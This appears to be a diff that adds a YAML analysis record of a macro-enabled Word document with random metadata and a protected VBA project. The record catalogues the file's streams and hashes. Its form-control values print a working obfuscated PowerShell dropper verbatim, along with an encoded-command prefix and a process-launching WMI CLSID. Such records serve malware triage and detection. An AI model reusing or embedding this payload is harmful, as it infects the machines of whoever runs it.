@@ -1,0 +1,253 @@
+file:
+  name: c1a4878cbd32046e2fd73bbd910c62354c22ba5e53f10451420fd2f7e778a90c
+  sha256: c1a4878cbd32046e2fd73bbd910c62354c22ba5e53f10451420fd2f7e778a90c
+  size: 74752
+  container: cfb
+  format: doc
+  office_family: word
+  metadata:
+    codepage: 1251
+    title: kmpfeasehdkgzczvykoqteekl
+    subject: fmupxymxyqxqmytcgdllcpopjg
+    application: Microsoft Office Word
+    created: 25.04.2018 21:21:00 UTC
+    modified: 16.07.2019 20:40:00 UTC
+  features:
+    vba_project: true
+  inherited_features:
+    vba_project: true
+  cfb:
+    sector_size: 512
+    fat_sector_count: 2
+    first_directory_sector: 116
+    root_clsid: 00020906-0000-0000-C000-000000000046
+    root_clsid_info:
+      name: Microsoft Word 97-2003 Document
+      references:
+      - https://strontic.github.io/xcyclopedia/library/clsid_00020906-0000-0000-C000-000000000046.html
+      notes:
+      - 'ProgID: Word.Document.8'
+    stream_count: 16
+    storage_count: 4
+    entries:
+    - path: /
+      type: storage
+    - path: /Data
+      type: stream
+      size: 39180
+      sha256: ebf717d54011977c51598403ae65115b222717595f98ec224845f41c807c1ec1
+    - path: /1Table
+      type: stream
+      size: 7135
+      sha256: 2f3903aaac5a6b7243ae226b8d5f7116c3af95373613787f487885fbdedc78b5
+      embedded_documents:
+      - offset: 1842
+        sha256: 14a7d2d59a880052f5451711195b969cd3c90ce1a0112fbdc3dd24737dfe64b6
+        size: 3138
+        file:
+          sha256: 14a7d2d59a880052f5451711195b969cd3c90ce1a0112fbdc3dd24737dfe64b6
+          size: 3138
+          container: ooxml_zip
+          format: office_theme
+          office_family: unknown
+          relationships:
+          - id: rId1
+            type: officeDocument
+            target: theme/theme/themeManager.xml
+          struct:
+          - path: '[Content_Types].xml'
+            sha256: 6c98d4f2b62b4db730884f9bd6d27e5360693eaad02d9cdbaa0e71c4c747450b
+            content_type: application/vnd.openxmlformats-package.content-types+xml
+            part_kind: content_types
+          - path: _rels/.rels
+            sha256: d2d8276ca63e307268dbf1bef2fbf45ba4c65c27494555a7742761c22984f1af
+            content_type: application/vnd.openxmlformats-package.relationships+xml
+            part_kind: relationships
+          - path: theme/theme/_rels/themeManager.xml.rels
+            sha256: 2983db3781942d11b9497551888ee8774f861ff9cbc5c64ddb79eaa0698f87bd
+            content_type: application/vnd.openxmlformats-package.relationships+xml
+            part_kind: relationships
+          - path: theme/theme/theme1.xml
+            sha256: 2fc1eb21b61950e440496e896ec96386689edad2ca3bd95df0c134b32afe6431
+            content_type: application/vnd.openxmlformats-officedocument.theme+xml
+            part_kind: theme
+          - path: theme/theme/themeManager.xml
+            sha256: 09ddbe6d159c1fae7299f5d4e1281dad6068331d9f651f45a51265277b80f0ed
+            content_type: application/vnd.openxmlformats-officedocument.themeManager+xml
+            part_kind: theme
+            relationships:
+            - id: rId1
+              type: theme
+              target: theme/theme/theme1.xml
+    - path: /Macros
+      type: storage
+    - path: /Macros/VBA
+      type: storage
+    - path: /Macros/VBA/dir
+      type: stream
+      size: 836
+      sha256: 41bb18c77c375cbbacc85378e0a6ed7facb679ff97b0e40e91c6b11018e559c9
+    - path: /Macros/VBA/ThisDocument
+      type: stream
+      size: 1552
+      sha256: b54733ad4299b30de646f401386b876479cf10b3069d882576ec39478c958ddc
+    - path: /Macros/VBA/_VBA_PROJECT
+      type: stream
+      size: 3255
+      sha256: 49a977884e5482f759073bd6c5ec72206aaf5796b84fff8e0183681efb3fd3e0
+    - path: /Macros/VBA/tlesihplciuand
+      type: stream
+      size: 1187
+      sha256: 80f63be84d32c29eacb2d1058568bf9c9c93f054af9208b00a8d39cde49a6207
+    - path: /Macros/PROJECT
+      type: stream
+      size: 494
+      sha256: cfb6216bf97c2dac619b573c5342b0f813def4ddd0ec4e18a04c780c75262517
+    - path: /Macros/PROJECTwm
+      type: stream
+      size: 86
+      sha256: 82dc73c25007fd9737ad239e44699ed9eea2444e3a00700820cb56c44cf5722a
+    - path: /Macros/tlesihplciuand
+      type: storage
+    - path: /Macros/tlesihplciuand/f
+      type: stream
+      size: 170
+      sha256: 5b0e7093190473c4ed487cf9a6f7257841d35d1981949bf15de60ee818bb2c78
+    - path: /Macros/tlesihplciuand/o
+      type: stream
+      size: 2344
+      sha256: ac361fb63216102eca013c1ba2db9964ca62ffa8dd35301735869b53f95e6424
+    - path: "/Macros/tlesihplciuand/\x01CompObj"
+      type: stream
+      size: 97
+      sha256: 057e3d39cd6e6b882c9cebfb56920db712f49cd628b35bf58e1fd544c0bea20b
+    - path: "/Macros/tlesihplciuand/\x03VBFrame"
+      type: stream
+      size: 296
+      sha256: 104727269c19443cfd7b3ee8c95867b4dd7e62176011650ea52c6f46d25e5550
+    - path: "/\x01CompObj"
+      type: stream
+      size: 114
+      sha256: f70fe384c672865fff4bb8ab60d73098bc751e8f2aa915b8aff2e2085648b428
+    - path: /WordDocument
+      type: stream
+      size: 4096
+      sha256: 551b8fa607b215c2531adff95c6be096d9ca6a7a056288b9e2729532a3d99012
+    - path: "/\x05SummaryInformation"
+      type: stream
+      size: 4096
+      sha256: 6dca513f3a4a4ac3737e87db3f58c40e1b9b42ff0ddb9671c23a62d49570f3f0
+    - path: "/\x05DocumentSummaryInformation"
+      type: stream
+      size: 4096
+      sha256: d2a1b182564277d31692804c900f15b1168b48bb8f6847905584eb1c9ecff5b7
+  vba_projects:
+  - source: c1a4878cbd32046e2fd73bbd910c62354c22ba5e53f10451420fd2f7e778a90c
+    source_sha256: c1a4878cbd32046e2fd73bbd910c62354c22ba5e53f10451420fd2f7e778a90c
+    codepage: 1251
+    name: Project
+    id: '{F1930073-CB97-4DD3-8E70-02E7C29AEB97}'
+    protected: true
+    protection:
+      cmg_len: 24
+      dpb_len: 22
+      gc_len: 18
+    entries:
+    - kind: document
+      name: ThisDocument
+      raw_value: ThisDocument/&H00000000
+    - kind: package
+      name: '{AC9F2F90-E877-11CE-9F68-00AA00574A4F}'
+      raw_value: '{AC9F2F90-E877-11CE-9F68-00AA00574A4F}'
+    - kind: base_class
+      name: tlesihplciuand
+      raw_value: tlesihplciuand
+    references:
+    - kind: registered
+      name: stdole
+      raw_value: '*\G{00020430-0000-0000-C000-000000000046}#2.0#0#C:\Windows\System32\stdole2.tlb#OLE Automation'
+      guid: 00020430-0000-0000-C000-000000000046
+      version: '2.0'
+      lcid: '0'
+      path: C:\Windows\System32\stdole2.tlb
+      description: OLE Automation
+    - kind: project
+      name: Normal
+      raw_value: '*\CNormal'
+      version: '1595115639.8'
+      path: Normal
+    - kind: registered
+      name: Office
+      raw_value: '*\G{2DF8D04C-5BFA-101B-BDE5-00AA0044DE52}#2.0#0#C:\Program Files\Common Files\Microsoft Shared\OFFICE16\MSO.DLL#Microsoft Office 16.0 Object Library'
+      guid: 2DF8D04C-5BFA-101B-BDE5-00AA0044DE52
+      version: '2.0'
+      lcid: '0'
+      path: C:\Program Files\Common Files\Microsoft Shared\OFFICE16\MSO.DLL
+      description: Microsoft Office 16.0 Object Library
+    - kind: control
+      name: MSForms
+      raw_value: '*\G{0D452EE1-E08F-101A-852E-02608C4D0BB4}#2.0#0#C:\WINDOWS\system32\FM20.DLL#Microsoft Forms 2.0 Object Library'
+      guid: 0D452EE1-E08F-101A-852E-02608C4D0BB4
+      version: '2.0'
+      lcid: '0'
+      cookie: '1'
+      path: C:\WINDOWS\system32\FM20.DLL
+      description: Microsoft Forms 2.0 Object Library
+    modules:
+    - name: ThisDocument
+      kind: document_or_class
+      stream: ThisDocument
+      sha256: 14640e87ac9787c263f05e62efd3d4a53362f935c80cd88a59aa53d00049dadd
+      stream_size: 1552
+      stream_sha256: b54733ad4299b30de646f401386b876479cf10b3069d882576ec39478c958ddc
+      source_offset: 1165
+      pcode:
+        compiled_sha256: ad811f578ad544b92108f16bae34b715675478aa0180909f8b776ae6740edcb0
+        version: 178
+        vba_version: 7
+        is_64bit: true
+        line_count: 10
+        line_table_offset: 839
+        pcode_start: 975
+    - name: tlesihplciuand
+      kind: document_or_class
+      stream: tlesihplciuand
+      sha256: 50f0fff1d0e8e35010ca9883393b28b12c84a05ca2f29c19ac67c74ee5925921
+      stream_size: 1187
+      stream_sha256: 80f63be84d32c29eacb2d1058568bf9c9c93f054af9208b00a8d39cde49a6207
+      source_offset: 951
+      pcode:
+        compiled_sha256: 65a93180d1a7302f3204d0777351c749a779565b0bd3c969e2553075c80a6947
+        version: 178
+        vba_version: 7
+        is_64bit: true
+        line_count: 0
+        line_table_offset: 921
+        pcode_start: 937
+    form_properties:
+    - form: tlesihplciuand
+      property: Caption
+      value: UserForm1
+    form_controls:
+    - form: tlesihplciuand
+      index: 0
+      property: Value
+      value: IAAoACAALgAoACcAbgBFAHcAJwArACcALQBPAEIAJwArACcAagAnACsAJwBlAGMAdAAnACkAIAAgAFMAWQBTAFQAYABlAG0AYAAuAGkAbwBgAC4AQwBPAE0AUABSAGAARQBgAHMAUwBpAE8AYABOAC4AZABlAGYAbABBAFQAZQBgAFMAVABSAEUAQQBtACgAWwBzAHkAUwB0AGUAbQAuAEkATwAuAE0ARQBNAE8AcgBZAHMAdAByAGUAQQBtAF0AWwBzAFkAUwBUAGUATQAuAEMATwBOAFYAZQByAFQAXQA6ADoARgBSAG8ATQBCAGEAcwBlADYANABzAHQAcgBpAG4ARwAoACcAVABaAEIAUgBiADQASQB3AEYASQBYAGYAbAArAHcALwA5AEkARwBsAEUARwBjAEoARABxAE4AQwB5AEwASwBJAE0AVwBRAEcAagBiAHEANABaAEYAdABpAHcAUQBMAGQAQwBtADEAbwBGAFIAbgB4AHYANAA4AGwANgB2AFoAeQA3ADgAcwA1ADkANQA3AHYAYQBFAEUAZABDAFAAeQA4AEEAaAA2AEEAZQBDAG8AVwAvAGcASwA2ADIAbwB1AG8AeABHAGIAagBhAGEAUQA0AE8ASAB0AEoAUwBsAEgAeQBoAEQATABTAGcAZQArAHcAbwA1ADAATgBIAFkAagBJAGsAYgBSAGkAYgBpAGUAagBsADUAMgBIAGQARgBqAEEARABpAFIAVgBsADcAYwByACsAaQBTAHgAZwBnAFkASQB5AFgAYQA5AFIAUgBzAFMAYgBjAGMAegBTAHMASwAxAHEAeAAzADIAUwAzAC8AKwA5AEQAMwAyAFkASwBhAFUAYwBFAHcAegBpAFgARgBlAE0AMABaAG8AVgBPAEsATQA1AGsAaAB4AFkAYwBxADYANABtAGEAUwBjAGwANABoAGsAWQBsAEgANQB1ADIATwBNAGMATgBTADkAbABGADYAWgBCAEIASgB3AGEAagBTADQAUgAwADAAMwBJAFMAWABCAE0AZQBaAHIAZwBVAEwAawBkAHMAaAAzAFEAQgBhAGcATwBzAFQAbwAxAEYAbAAzAFoAdwBqAEkAcAA5AFgASQBlAFAAWQBUAHcASQAyACsAVABQAGMAZwB6AE8AdgA0AFEAWQBKADAAUABVAFcAWgBFAHAAVQBOADIAZwBwAEYARwBsAEgAMwBtAEoAYwBGAEkAaABOAHcAcQBuAEsAUQBEAGMAbABvAEQAYwBhAEQAQQB6AFEAdgBQAGsAVQBwAHcAVwBYAGkAcwBZAFMATABVAG8AZQBFAHkAawAvAEgARwBlADEAeABrAHUAbABYAHkAOQBIAGIAYwBvAHYAOQAzAFMASwBzAFkAcQB6ADUAbgBSAHkAUQBUAEIANQAxAGYAOABGAEsAMgBaAHoANwBLADkAVQBHAFIAUwBwAGYAbQBuAEcARwB2AGEAUgBOAFgAcABBAGwAbQAyAGgAbgBqADAAMABVAC8AbgBiAEIAagBRAE0AOQAvAGIAbQBCAHcAPQA9ACcAKQAgACwAWwBzAFkAcwBUAGUAbQAuAGkAbwAuAGMATwBNAHAAUgBlAFMAcwBpAE8ATgAuAEMAbwBtAHAAcgBlAHMAcwBJAE8ATgBNAE8ARABFAF0AOgA6AEQARQBDAG8AbQBwAHIAZQBTAFMAIAApAHwAJgAoACcAZgAnACsAJwBvAHIAZQAnACsAJwBhAGMASAAnACkAewAgACYAKAAnAE4ARQBXAC0AbwBiACcAKwAnAEoAJwArACcARQBjAFQAJwApACAAIABpAGAAbwAuAGAAUwBgAFQAcgBlAGEAbQBSAEUAQQBEAEUAUgAoACQAXwAsAFsAcwB5AFMAVABlAG0ALgBUAEUAeABUAC4ARQBOAGMAbwBkAEkAbgBHAF0AOgA6AGEAcwBDAGkAaQApACAAfQB8AC4AKAAnAEYAbwByAEUAYQAnACsAJwBDACcAKwAnAEgAJwApAHsAJABfAC4AcgBlAGEAZAB0AG8AZQBuAGQAKAApACAAfQAgACkAIAB8AC4AKAAnAEkAJwArACcARQAnACAAKwAgACcAWAAnACkA
+    - form: tlesihplciuand
+      index: 1
+      property: Value
+      value: new:72C24DD5-D70A-438B-8A42-98424B88AFB8
+    - form: tlesihplciuand
+      index: 2
+      property: Value
+      value: 'POWERSHELL -Enc '
+    form_strings:
+    - form: Macros/tlesihplciuand
+      index: 0
+      value: IAAoACAALgAoACcAbgBFAHcAJwArACcALQBPAEIAJwArACcAagAnACsAJwBlAGMAdAAnACkAIAAgAFMAWQBTAFQAYABlAG0AYAAuAGkAbwBgAC4AQwBPAE0AUABSAGAARQBgAHMAUwBpAE8AYABOAC4AZABlAGYAbABBAFQAZQBgAFMAVABSAEUAQQBtACgAWwBzAHkAUwB0AGUAbQAuAEkATwAuAE0ARQBNAE8AcgBZAHMAdAByAGUAQQBtAF0AWwBzAFkAUwBUAGUATQAuAEMATwBOAFYAZQByAFQAXQA6ADoARgBSAG8ATQBCAGEAcwBlADYANABzAHQAcgBpAG4ARwAoACcAVABaAEIAUgBiADQASQB3AEYASQBYAGYAbAArAHcALwA5AEkARwBsAEUARwBjAEoARABxAE4AQwB5AEwASwBJAE0AVwBRAEcAagBiAHEANABaAEYAdABpAHcAUQBMAGQAQwBtADEAbwBGAFIAbgB4AHYANAA4AGwANgB2AFoAeQA3ADgAcwA1ADkANQA3AHYAYQBFAEUAZABDAFAAeQA4AEEAaAA2AEEAZQBDAG8AVwAvAGcASwA2ADIAbwB1AG8AeABHAGIAagBhAGEAUQA0AE8ASAB0AEoAUwBsAEgAeQBoAEQATABTAGcAZQArAHcAbwA1ADAATgBIAFkAagBJAGsAYgBSAGkAYgBpAGUAagBsADUAMgBIAGQARgBqAEEARABpAFIAVgBsADcAYwByACsAaQBTAHgAZwBnAFkASQB5AFgAYQA5AFIAUgBzAFMAYgBjAGMAegBTAHMASwAxAHEAeAAzADIAUwAzAC8AKwA5AEQAMwAyAFkASwBhAFUAYwBFAHcAegBpAFgARgBlAE0AMABaAG8AVgBPAEsATQA1AGsAaAB4AFkAYwBxADYANABtAGEAUwBjAGwANABoAGsAWQBsAEgANQB1ADIATwBNAGMATgBTADkAbABGADYAWgBCAEIASgB3AGEAagBTADQAUgAwADAAMwBJAFMAWABCAE0AZQBaAHIAZwBVAEwAawBkAHMAaAAzAFEAQgBhAGcATwBzAFQAbwAxAEYAbAAzAFoAdwBqAEkAcAA5AFgASQBlAFAAWQBUAHcASQAyACsAVABQAGMAZwB6AE8AdgA0AFEAWQBKADAAUABVAFcAWgBFAHAAVQBOADIAZwBwAEYARwBsAEgAMwBtAEoAYwBGAEkAaABOAHcAcQBuAEsAUQBEAGMAbABvAEQAYwBhAEQAQQB6AFEAdgBQAGsAVQBwAHcAVwBYAGkAcwBZAFMATABVAG8AZQBFAHkAawAvAEgARwBlADEAeABrAHUAbABYAHkAOQBIAGIAYwBvAHYAOQAzAFMASwBzAFkAcQB6ADUAbgBSAHkAUQBUAEIANQAxAGYAOABGAEsAMgBaAHoANwBLADkAVQBHAFIAUwBwAGYAbQBuAEcARwB2AGEAUgBOAFgAcABBAGwAbQAyAGgAbgBqADAAMABVAC8AbgBiAEIAagBRAE0AOQAvAGIAbQBCAHcAPQA9ACcAKQAgACwAWwBzAFkAcwBUAGUAbQAuAGkAbwAuAGMATwBNAHAAUgBlAFMAcwBpAE8ATgAuAEMAbwBtAHAAcgBlAHMAcwBJAE8ATgBNAE8ARABFAF0AOgA6AEQARQBDAG8AbQBwAHIAZQBTAFMAIAApAHwAJgAoACcAZgAnACsAJwBvAHIAZQAnACsAJwBhAGMASAAnACkAewAgACYAKAAnAE4ARQBXAC0AbwBiACcAKwAnAEoAJwArACcARQBjAFQAJwApACAAIABpAGAAbwAuAGAAUwBgAFQAcgBlAGEAbQBSAEUAQQBEAEUAUgAoACQAXwAsAFsAcwB5AFMAVABlAG0ALgBUAEUAeABUAC4ARQBOAGMAbwBkAEkAbgBHAF0AOgA6AGEAcwBDAGkAaQApACAAfQB8AC4AKAAnAEYAbwByAEUAYQAnACsAJwBDACcAKwAnAEgAJwApAHsAJABfAC4AcgBlAGEAZAB0AG8AZQBuAGQAKAApACAAfQAgACkAIAB8AC4AKAAnAEkAJwArACcARQAnACAAKwAgACcAWAAnACkA
+    - form: Macros/tlesihplciuand
+      index: 1
+      value: new:72C24DD5-D70A-438B-8A42-98424B88AFB8
+    - form: Macros/tlesihplciuand
+      index: 2
+      value: 'POWERSHELL -Enc '
